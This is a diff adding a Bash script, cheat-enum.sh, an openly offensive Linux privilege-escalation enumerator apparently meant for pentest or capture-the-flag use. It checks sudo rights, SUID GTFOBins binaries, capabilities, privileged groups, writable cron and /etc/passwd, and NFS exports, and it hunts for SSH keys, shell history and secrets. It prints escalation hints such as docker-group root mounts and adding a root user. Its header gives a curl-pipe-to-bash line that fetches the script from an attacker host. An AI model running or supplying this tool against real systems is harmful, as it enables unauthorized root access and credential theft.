@@ -1,0 +1,182 @@
+#!/bin/bash
+# cheat-enum.sh - focused Linux privesc enumerator, mirrors the isuk4 Linux PrivEsc cheatsheet.
+# Only checks the cheatsheet's vectors, tags each hit, flags what actually escalates. No LinPEAS firehose.
+#
+#   fast pass:  bash cheat-enum.sh
+#   deep pass:  bash cheat-enum.sh --deep        # adds full cred/file crawl across /
+#   from Kali:  curl -s http://<IP>/cheat-enum.sh | bash          (add -s --deep via: ... | bash -s -- --deep)
+#
+# GTFOBins is matched offline from an embedded list (no internet needed on the target).
+
+DEEP=0; [ "$1" = "--deep" ] && DEEP=1
+G="\033[32m"; Y="\033[33m"; C="\033[36m"; D="\033[90m"; R="\033[31m"; X="\033[0m"
+HITS=""
+sec(){ printf "\n${C}==== %s ====${X}\n" "$1"; }
+hit(){ printf "  ${G}[%s] %s${X}\n" "$1" "$2"; HITS="$HITS $1"; }
+note(){ printf "  ${D}%s${X}\n" "$1"; }
+warn(){ printf "  ${R}%s${X}\n" "$1"; }
+ME=$(id -un 2>/dev/null); MYGROUPS=$(id -Gn 2>/dev/null)
+
+# GTFOBins binaries abusable via SUID or sudo (offline subset - the ones that actually come up)
+GTFO="aa-exec ab agetty alpine ar aria2c arj arp as ascii-xfr ash aspell atobm awk base32 base64 basenc basez bash bc bconsole bridge busctl busybox bzip2 cabal capsh cat chmod choom chown chroot clamscan cmp column comm cp cpio cpulimit csh csplit csvtool cupsfilter curl cut dash date dd debugfs dialog diff dig distcc dmsetup dosbox dpkg dvips ed efax emacs env eqn espeak expand expect file find flock fmt fold gawk gcc gdb genie genisoimage ghc ghci gimp ginsh git grep gtester gzip hd head hexdump highlight hping3 iconv install ionice ip ispell jjs join journalctl jq jrunscript julia ksh ld.so less links logsave look lua make mawk more mosquitto msgattrib msgcat msgconv msgfilter msgmerge msguniq multitime mv mysql nano nasm nawk nc ncftp nft nice nl nm nmap node nohup nroff nsenter octave od openssl openvpn pandoc paste pdftex perl pexec pg php pic pico pip pkexec pr pry psql ptx python python3 rake readelf red redcarpet restic rev rlwrap rpm rpmquery rsync ruby run-mailcap run-parts rview rvim sash scanmem scp screen script sed service setarch setfacl setlock sftp sg shuf slsh smbclient snap socat soelim softlimit sort split sqlite3 ss ssh ssh-agent ssh-keygen ssh-keyscan sshpass start-stop-daemon stdbuf strace strings su sudo sysctl systemctl tac tail tar taskset tbl tclsh tcpdump tdbtool tee terraform tex tftp tic time timeout tmux troff ul unexpand uniq unshare unsquashfs unzip update-alternatives uudecode uuencode vagrant valgrind vi view vigr vim vimdiff vipw w3m wall watch wc wget whiptail wish xargs xdotool xmodmap xmore xpad xxd xz yash zip zsh zsoelim"
+# standard SUID that ship with the OS - not a finding on their own (reduces noise)
+STDSUID="su sudo mount umount passwd chsh chfn newgrp gpasswd ping ping6 fusermount fusermount3 ntfs-3g dbus-daemon-launch-helper polkit-agent-helper-1 ssh-keysign Xorg snap-confine unix_chkpwd pam_timestamp_check at expiry chage"
+
+printf "${Y}whoami: %s   groups: %s   deep=%s${X}\n" "$ME" "$MYGROUPS" "$DEEP"
+[ "$(id -u)" = "0" ] && warn "You are UID 0 (root). Writable/SUID results reflect root - run as the low-priv user you're escalating FROM."
+
+# ================= OS / KERNEL =================
+sec "OS / kernel (version -> match exploits offline)"
+note "$(cat /etc/os-release 2>/dev/null | grep -E '^(PRETTY_NAME|VERSION)=' | tr '\n' ' ')"
+note "kernel: $(uname -a)"
+# in-container?
+if [ -f /.dockerenv ] || grep -qiE 'docker|lxc|kubepods' /proc/1/cgroup 2>/dev/null; then hit CONTAINER "inside a container (dockerenv/cgroup) - escape target, check docker.sock / caps / mounts"; fi
+if [ -r /run/secrets/kubernetes.io/serviceaccount/token ] || [ -r /var/run/secrets/kubernetes.io/serviceaccount/token ]; then hit K8S "readable Kubernetes service-account token present"; fi
+
+# ================= SUDO =================
+sec "sudo rights / version"
+SUDOV=$(sudo -V 2>/dev/null | head -1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+[A-Za-z0-9]*')
+[ -n "$SUDOV" ] && note "sudo version: $SUDOV  (Baron Samedit CVE-2021-3156 affects < 1.9.5p2; CVE-2023-22809 -e via sudoedit)"
+SUDOL=$(sudo -n -l 2>/dev/null)
+if [ -n "$SUDOL" ]; then
+  echo "$SUDOL" | grep -qi 'NOPASSWD' && hit SUDO "NOPASSWD entries present (no password needed):"
+  echo "$SUDOL" | grep -qiE '\(ALL(\s*:\s*ALL)?\)\s*ALL' && hit SUDO "you can run ALL commands as root -> sudo su"
+  echo "$SUDOL" | grep -qi 'env_keep.*LD_PRELOAD' && hit LDPRELOAD "sudo env_keep has LD_PRELOAD -> build root.so (cheatsheet 3.2)"
+  echo "$SUDOL" | grep -qi 'env_keep.*LD_LIBRARY_PATH' && hit LDPATH "sudo env_keep has LD_LIBRARY_PATH -> hijack a loaded lib (cheatsheet 3.3)"
+  echo "$SUDOL" | grep -qiE 'env_keep.*PYTHONPATH|SETENV' && hit PYPATH "sudo keeps PYTHONPATH / SETENV -> PYTHONPATH hijack (cheatsheet 3.6)"
+  # cross-ref each allowed binary with GTFOBins
+  for b in $(echo "$SUDOL" | grep -oE '/[^ ,]+' | xargs -r -n1 basename 2>/dev/null | sort -u); do
+    echo " $GTFO " | grep -q " $b " && hit SUDO "sudo-allowed GTFOBins binary: $b -> gtfobins.github.io/gtfobins/$b (use its 'sudo' method)"
+  done
+  echo "$SUDOL" | sed 's/^/    /' | while read -r l; do note "$l"; done
+else
+  note "sudo -n -l: nothing (or password required)"
+fi
+
+# ================= SUID / SGID =================
+# Detected = GTFOBins name match. Non-detected (non-default) SUID are shown too (yellow), because one may be
+# a RENAMED GTFOBins binary or a custom suid - renamed copies are unmasked by hashing vs the real binaries.
+sec "SUID / SGID binaries"
+HASH=$(command -v sha256sum || command -v md5sum || command -v sha1sum)
+nonstd=""
+for f in $(find / -perm -4000 -type f 2>/dev/null); do
+  b=$(basename "$f")
+  if echo " $STDSUID " | grep -q " $b "; then continue   # expected default (su/sudo/mount/passwd...), skip
+  elif echo " $GTFO " | grep -q " $b "; then hit SUID "GTFOBins SUID: $f -> gtfobins.github.io/gtfobins/$b (suid method = root)"
+  else nonstd="$nonstd $f"; fi
+done
+# the non-detected list: unmask renamed GTFOBins copies by hash, else surface for manual review
+for f in $nonstd; do
+  m=""
+  if [ -n "$HASH" ]; then
+    fh=$("$HASH" "$f" 2>/dev/null | cut -d' ' -f1)
+    if [ -n "$fh" ]; then
+      for g in $GTFO; do p=$(command -v "$g" 2>/dev/null); { [ -n "$p" ] && [ -f "$p" ]; } || continue
+        [ "$("$HASH" "$p" 2>/dev/null | cut -d' ' -f1)" = "$fh" ] && { m="$g"; break; }; done
+    fi
+  fi
+  if [ -n "$m" ]; then hit SUID "RENAMED GTFOBins SUID: $f = copy of '$m' -> gtfobins.github.io/gtfobins/$m (suid method = root)"
+  else warn "non-detected SUID - verify manually (custom binary; test for cmd-exec/file-read/write): $f"; fi
+done
+find / -perm -4000 -type f 2>/dev/null | grep -q '/pkexec$' && hit SUID "pkexec is SUID -> PwnKit (CVE-2021-4034) if unpatched polkit"
+# SGID GTFOBins
+for f in $(find / -perm -2000 -type f 2>/dev/null); do
+  b=$(basename "$f"); echo " $GTFO " | grep -q " $b " && hit SGID "GTFOBins SGID: $f -> gtfobins.github.io/gtfobins/$b"
+done
+
+# ================= CAPABILITIES =================
+sec "File capabilities"
+getcap -r / 2>/dev/null | while read -r line; do
+  case "$line" in
+    *cap_setuid*|*cap_setgid*) hit CAP "$line  -> setuid(0) via this binary = root" ;;
+    *cap_dac_override*|*cap_dac_read_search*) hit CAP "$line  -> read/overwrite any file (e.g. /etc/shadow)" ;;
+    *cap_sys_admin*|*cap_sys_ptrace*|*cap_sys_module*) hit CAP "$line  -> powerful cap, likely root" ;;
+    *cap_chown*|*cap_fowner*) hit CAP "$line  -> change ownership/perms of any file" ;;
+    *) note "$line" ;;
+  esac
+done
+
+# ================= PRIVILEGED GROUPS =================
+sec "Privileged group membership"
+for g in docker lxd lxc disk adm sudo wheel shadow video; do
+  echo " $MYGROUPS " | grep -q " $g " && case "$g" in
+    docker) hit GROUP "in 'docker' -> docker run -v /:/mnt --rm -it alpine chroot /mnt sh (cheatsheet 4.1)" ;;
+    lxd|lxc) hit GROUP "in '$g' -> import alpine image, privileged container, mount host / (cheatsheet 4.3)" ;;
+    disk)   hit GROUP "in 'disk' -> debugfs /dev/sdaX, read/write any file incl /etc/shadow (cheatsheet 4.4)" ;;
+    adm)    hit GROUP "in 'adm' -> read all /var/log, hunt creds/tokens (cheatsheet 4.5)" ;;
+    sudo|wheel) hit GROUP "in '$g' -> you can sudo (check sudo -l above)" ;;
+    shadow) hit GROUP "in 'shadow' -> /etc/shadow is readable, crack hashes" ;;
+    *) note "in group: $g" ;;
+  esac
+done
+# exposed docker socket (no group needed)
+for s in $(find / -name '*.sock' 2>/dev/null | grep -i docker); do
+  [ -w "$s" ] && hit DOCKER "writable docker socket: $s -> docker -H unix://$s run --privileged -v /:/h ... (cheatsheet 4.2)"
+done
+
+# ================= CRON =================
+sec "Cron: writable script/dir a root job runs"
+SCR=$(grep -rhoE '/[^[:space:]]+\.(sh|py|pl|rb)' /etc/crontab /etc/cron.d/ 2>/dev/null | sort -u)
+for s in $SCR; do
+  if [ -w "$s" ]; then hit CRON "cron script writable: $s -> inject payload, waits for root cron"
+  else d=$(dirname "$s"); [ -w "$d" ] && hit CRON "cron script DIR writable: $d (for $s) -> replace the script"; fi
+done
+for d in /etc/cron.d /etc/cron.daily /etc/cron.hourly /etc/cron.weekly /etc/cron.monthly /var/spool/cron/crontabs; do
+  [ -w "$d" ] && hit CRON "cron dir writable: $d -> drop a job"
+done
+grep -E '^PATH=' /etc/crontab 2>/dev/null | grep -qE '(^|:)(/tmp|/home|\.)(:|$)' && hit CRON "relative/writable PATH in /etc/crontab -> PATH hijack a cron command"
+
+# ================= SENSITIVE FILES =================
+sec "Sensitive files (passwd/shadow/sudoers)"
+[ -w /etc/passwd ]  && hit PASSWD "/etc/passwd is WRITABLE -> add a root user (openssl passwd)"
+[ -w /etc/shadow ]  && hit SHADOW "/etc/shadow is WRITABLE -> overwrite root hash"
+[ -r /etc/shadow ]  && hit SHADOW "/etc/shadow is READABLE -> dump + crack (unshadow | john)"
+[ -w /etc/sudoers ] && hit SUDO "/etc/sudoers is WRITABLE -> grant yourself ALL"
+awk -F: '($2!="x"&&$2!="*"&&$2!="!"&&$2!=""){print}' /etc/passwd 2>/dev/null | grep -q . && hit PASSWD "/etc/passwd contains inline password hashes -> crack them"
+
+# ================= NFS / LOGROTATE / TMUX =================
+sec "NFS / logrotate / tmux"
+grep -s no_root_squash /etc/exports 2>/dev/null | grep -v '^#' | while read -r l; do hit NFS "no_root_squash export: $l -> mount, drop a SUID root binary (cheatsheet NFS)"; done
+LR=$(logrotate --version 2>/dev/null | head -1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+')
+[ -n "$LR" ] && note "logrotate $LR (logrotten: 3.8.6/3.11.0/3.15.0/3.18.0 and nearby vulnerable)"
+ps -eo user,args 2>/dev/null | grep '[t]mux' | grep -q '^root' && hit TMUX "root-owned tmux running -> attach via its -S socket (cheatsheet Tmux hijack)"
+
+# ================= SHARED-OBJECT / RUNPATH (SUID) =================
+sec "SUID binaries with writable RUNPATH (.so hijack)"
+for f in $(find / -perm -4000 -type f 2>/dev/null); do
+  rp=$(readelf -d "$f" 2>/dev/null | grep -E 'R(UN)?PATH' | grep -oE '\[[^]]+\]' | tr -d '[]')
+  [ -z "$rp" ] && continue
+  IFS=':' ; for d in $rp; do [ -d "$d" ] && [ -w "$d" ] && hit SO "SUID $f has WRITABLE RUNPATH $d -> plant .so (cheatsheet 3.1)"; done; unset IFS
+done
+
+# ================= FAST CRED SPOTS =================
+sec "Quick cred spots (use --deep for full crawl)"
+for h in /root /home/*; do [ -r "$h/.ssh" ] && ls "$h/.ssh"/id_* >/dev/null 2>&1 && hit CREDS "readable SSH keys in $h/.ssh"; done
+for hf in /root/.bash_history /home/*/.bash_history; do [ -r "$hf" ] && [ -s "$hf" ] && hit CREDS "readable shell history: $hf"; done
+find / -maxdepth 4 -name 'authorized_keys' -readable 2>/dev/null | while read -r k; do note "authorized_keys: $k"; done
+
+# ================= LOCAL SERVICES / PORTS =================
+sec "Listening ports (local services)"
+( ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null ) | grep -E 'LISTEN|:' | grep -E '127\.0\.0\.1|::1|0\.0\.0\.0' | sed 's/^/  /' | while read -r l; do note "$l"; done
+
+# ================= DEEP: cred / file crawl =================
+if [ "$DEEP" = "1" ]; then
+  sec "DEEP: credential & world-writable crawl"
+  note "... config/secret grep (slow) ..."
+  grep -rIl --exclude-dir={proc,sys,snap} -iE '(password|passwd|pwd|secret|api[_-]?key|BEGIN (RSA|OPENSSH) PRIVATE KEY)' \
+    /etc /opt /srv /var/www /home 2>/dev/null | head -40 | while read -r f; do hit CREDS "secret in: $f"; done
+  note "... writable files owned by root (highest value) ..."
+  find / -path /proc -prune -o -type f -perm -o+w -user root -print 2>/dev/null | grep -vE '^/(sys|proc)' | head -40 | while read -r f; do hit WRITABLE "root-owned world-writable file: $f"; done
+  note "... world-writable directories ..."
+  find / -path /proc -prune -o -type d -perm -o+w -print 2>/dev/null | grep -vE '^/(tmp|var/tmp|dev|run|sys|proc)$' | head -40 | while read -r d; do note "world-writable dir: $d"; done
+  note "... readable logs with creds (adm-style) ..."
+  grep -rIl --exclude-dir=journal -iE 'pass(word)?|secret|token|api[_-]?key' /var/log 2>/dev/null | head -20 | while read -r f; do hit CREDS "creds in log: $f"; done
+fi
+
+# ================= SUMMARY =================
+sec "SUMMARY - vectors found"
+if [ -n "$HITS" ]; then
+  for t in $(echo "$HITS" | tr ' ' '\n' | sort -u | grep .); do printf "  ${G}-> %s${X}\n" "$t"; done
+else
+  printf "  ${Y}No cheatsheet vector fired. Re-check sudo -l, SUID/GTFOBins, caps, and run --deep.${X}\n"
+fi
